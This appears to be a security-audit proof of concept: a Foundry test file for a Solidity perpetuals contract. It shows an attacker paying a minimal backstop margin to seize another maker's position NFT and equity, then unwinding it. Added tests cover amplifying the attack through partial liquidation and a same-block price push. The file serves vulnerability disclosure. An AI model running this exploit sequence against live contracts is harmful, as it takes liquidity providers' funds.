@@ -1,0 +1,253 @@
+// SPDX-License-Identifier: GPL-3.0-or-later
+pragma solidity 0.8.30;
+
+import {Base} from "../UnitBase.sol";
+import {Perp} from "../../src/Perp.sol";
+import {SafeTransferLib} from "@solady/src/utils/SafeTransferLib.sol";
+import "../../src/libraries/Constants.sol";
+import "../../src/libraries/Errors.sol";
+import "../../src/libraries/Structs.sol";
+import {console2} from "forge-std/console2.sol";
+import {SafeCastLib} from "@solady/src/utils/SafeCastLib.sol";
+
+contract BackstopSeizurePoC is Base {
+    using SafeTransferLib for address;
+    using SafeCastLib for *;
+
+    Perp public perp;
+    uint256 public makerPos1Id;
+    address public ATTACKER = makeAddr("ATTACKER");
+
+    function setUp() public override {
+        super.setUp();
+        perp = Perp(
+            PERP_FACTORY.createPerp(PERP_OWNER, PERP_NAME, PERP_SYMBOL, PERP_TOKEN_URI, modules, EMA_WINDOW, PERP_SALT)
+        );
+
+        deal(USDC, MAKER_1_OPENER, MAKER_1_MARGIN);
+        vm.startPrank(MAKER_1_OPENER);
+        USDC.safeApprove(address(perp), MAKER_1_MARGIN);
+        makerPos1Id = perp.openMaker(maker1Params);
+        vm.stopPrank();
+
+        // second, wider maker so capacity survives maker1's exit
+        deal(USDC, MAKER_2_OPENER, MAKER_2_MARGIN);
+        vm.startPrank(MAKER_2_OPENER);
+        USDC.safeApprove(address(perp), MAKER_2_MARGIN);
+        perp.openMaker(maker2Params);
+        vm.stopPrank();
+    }
+
+    uint256 public takerPosId;
+
+    function _driveToBackstoppable() internal {
+        deal(USDC, TAKER_1_OPENER, TAKER_1_MARGIN);
+        vm.startPrank(TAKER_1_OPENER);
+        USDC.safeApprove(address(perp), TAKER_1_MARGIN);
+        takerPosId = perp.openTaker(taker1Params);
+        vm.stopPrank();
+
+        updateBeacon(INITIAL_INDEX * 3 / 2);
+        perp.touch();
+        skip(1 hours);
+        perp.touch();
+        skip(1 weeks);
+        perp.touch();
+    }
+
+    function _tryBackstop(uint128 marginIn) internal returns (bool ok) {
+        uint256 snapId = vm.snapshotState();
+        deal(USDC, ATTACKER, marginIn);
+        vm.startPrank(ATTACKER);
+        USDC.safeApprove(address(perp), marginIn);
+        try perp.backstopMaker(makerPos1Id, marginIn, ATTACKER) {
+            ok = true;
+        } catch {
+            ok = false;
+        }
+        vm.stopPrank();
+        vm.revertToState(snapId);
+    }
+
+    function test_poc_minimalBackstopSeizesMakerEquity() public {
+        _driveToBackstoppable();
+
+        Position memory pre = perp.positions(makerPos1Id);
+        console2.log("maker deposited (USDC 6dp)", uint256(MAKER_1_MARGIN));
+        console2.log("stored margin before backstop", uint256(pre.margin));
+
+        // binary search minimal marginIn that satisfies both gates
+        uint128 lo = 0;
+        uint128 hi = 200e6;
+        require(_tryBackstop(hi), "hi does not work");
+        while (hi - lo > 1000) {
+            uint128 mid = lo + (hi - lo) / 2;
+            if (_tryBackstop(mid)) hi = mid;
+            else lo = mid;
+        }
+        uint128 minIn = hi;
+        console2.log("minimal marginIn required", uint256(minIn));
+
+        // execute the seizure for real
+        deal(USDC, ATTACKER, minIn);
+        vm.startPrank(ATTACKER);
+        USDC.safeApprove(address(perp), minIn);
+        perp.backstopMaker(makerPos1Id, minIn, ATTACKER);
+        vm.stopPrank();
+
+        assertEq(perp.ownerOf(makerPos1Id), ATTACKER, "nft not seized");
+        assertEq(USDC.balanceOf(ATTACKER), 0, "attacker spent minIn");
+        assertEq(USDC.balanceOf(MAKER_1_HOLDER), 0, "previous owner paid nothing");
+
+        // clear taker OI first so capacity checks allow the maker to withdraw
+        vm.prank(TAKER_1_HOLDER);
+        perp.adjustTaker(
+            AdjustTakerParams({posId: takerPosId, marginDelta: 0, perpDelta: -TAKER_1_PERP_DELTA, amt1Limit: 0})
+        );
+
+        // attacker unwinds: pull all liquidity, then close any residual perp exposure
+        Maker memory mk = perp.makerDetails(makerPos1Id);
+        vm.startPrank(ATTACKER);
+        perp.adjustMaker(
+            AdjustMakerParams({
+                posId: makerPos1Id,
+                marginDelta: 0,
+                liquidityDelta: -int128(mk.liquidity),
+                amt0Limit: 0,
+                amt1Limit: 0
+            })
+        );
+
+        Position memory mid = perp.positions(makerPos1Id);
+        if (mid.delta.amount0() != 0) {
+            perp.adjustTaker(
+                AdjustTakerParams({
+                    posId: makerPos1Id,
+                    marginDelta: 0,
+                    perpDelta: -int256(mid.delta.amount0()),
+                    amt1Limit: mid.delta.amount0() > 0 ? 0 : type(uint256).max
+                })
+            );
+        }
+        vm.stopPrank();
+
+        uint256 out = USDC.balanceOf(ATTACKER);
+        console2.log("attacker USDC recovered after unwind", out);
+        console2.log("attacker net profit", out > minIn ? out - minIn : 0);
+        console2.log("attacker net loss", out < minIn ? minIn - out : 0);
+    }
+
+    /// @notice AMPLIFICATION (1): pre-shrink the denominator with a partial liquidateMaker
+    function test_poc_preShrinkDenominator() public {
+        _driveToBackstoppable();
+
+        Maker memory mk = perp.makerDetails(makerPos1Id);
+
+        // sweep f = liquidityAmount / oldLiquidity
+        for (uint256 bps = 0; bps <= 500; bps += 100) {
+            uint256 snapId = vm.snapshotState();
+            uint128 amt = uint128(uint256(mk.liquidity) * bps / 10_000);
+            if (amt > 0) {
+                vm.prank(ATTACKER);
+                try perp.liquidateMaker(makerPos1Id, ATTACKER, amt) {}
+                catch {
+                    console2.log("f bps: liquidateMaker reverted", bps);
+                    vm.revertToState(snapId);
+                    continue;
+                }
+            }
+            uint256 liqFeeReceived = USDC.balanceOf(ATTACKER);
+
+            uint128 lo = 0;
+            uint128 hi = 200e6;
+            if (!_tryBackstop(hi)) {
+                console2.log("f bps: no longer backstoppable", bps);
+                vm.revertToState(snapId);
+                continue;
+            }
+            while (hi - lo > 1000) {
+                uint128 m = lo + (hi - lo) / 2;
+                if (_tryBackstop(m)) hi = m;
+                else lo = m;
+            }
+            console2.log("f bps", bps);
+            console2.log("  liq fee harvested by attacker", liqFeeReceived);
+            console2.log("  minimal marginIn", uint256(hi));
+            vm.revertToState(snapId);
+        }
+    }
+
+    /// @notice AMPLIFICATION (2): same-block AMM push to manufacture the trigger
+    function test_poc_triggerManufacture() public {
+        deal(USDC, TAKER_1_OPENER, TAKER_1_MARGIN);
+        vm.startPrank(TAKER_1_OPENER);
+        USDC.safeApprove(address(perp), TAKER_1_MARGIN);
+        takerPosId = perp.openTaker(taker1Params);
+        vm.stopPrank();
+
+        updateBeacon(INITIAL_INDEX * 3 / 2);
+        perp.touch();
+        skip(1 hours);
+        perp.touch();
+        // walk forward, recording the first step at which each route becomes possible
+        uint256 firstNatural = type(uint256).max;
+        uint256 firstPush = type(uint256).max;
+        for (uint256 step = 1; step <= 500; step++) {
+            if (step < 330) { skip(10 minutes); perp.touch(); continue; }
+            skip(10 minutes);
+            perp.touch();
+
+            if (firstNatural == type(uint256).max && _tryBackstop(200e6)) firstNatural = step;
+
+            if (firstPush == type(uint256).max) {
+                for (uint256 i = 1; i <= 8; i++) {
+                    uint256 snapId = vm.snapshotState();
+                    deal(USDC, ATTACKER, 1_000_000e6);
+                    vm.startPrank(ATTACKER);
+                    USDC.safeApprove(address(perp), type(uint256).max);
+                    bool swapped;
+                    try perp.openTaker(
+                        OpenTakerParams({
+                            holder: ATTACKER,
+                            margin: 500_000e6,
+                            perpDelta: int256(i) * 0.25e6,
+                            amt1Limit: type(uint256).max
+                        })
+                    ) {
+                        swapped = true;
+                    } catch {}
+                    vm.stopPrank();
+                    bool ok = swapped && _tryBackstop(200e6);
+                    vm.revertToState(snapId);
+                    if (ok) {
+                        firstPush = step;
+                        break;
+                    }
+                }
+            }
+            if (firstNatural != type(uint256).max && firstPush != type(uint256).max) break;
+        }
+        console2.log("first 10-min step backstoppable naturally", firstNatural);
+        console2.log("first 10-min step backstoppable with same-block push", firstPush);
+    }
+
+    /// @notice compare: what the owner would have received had the position simply been liquidated
+    function test_poc_liquidationReturnsEquityToOwner() public {
+        _driveToBackstoppable();
+
+        vm.prank(TAKER_1_HOLDER);
+        perp.adjustTaker(
+            AdjustTakerParams({posId: takerPosId, marginDelta: 0, perpDelta: -TAKER_1_PERP_DELTA, amt1Limit: 0})
+        );
+
+        Maker memory mk = perp.makerDetails(makerPos1Id);
+        vm.prank(LIQUIDATOR);
+        perp.liquidateMaker(makerPos1Id, LIQUIDATION_FEE_RECIPIENT, mk.liquidity);
+
+        console2.log("owner USDC after full liquidation", USDC.balanceOf(MAKER_1_HOLDER));
+        console2.log("liq fee recipient USDC", USDC.balanceOf(LIQUIDATION_FEE_RECIPIENT));
+        Position memory p = perp.positions(makerPos1Id);
+        console2.log("residual perp delta0 (converted to taker?)", int256(p.delta.amount0()));
+        console2.log("residual margin", uint256(p.margin));
+    }
+}
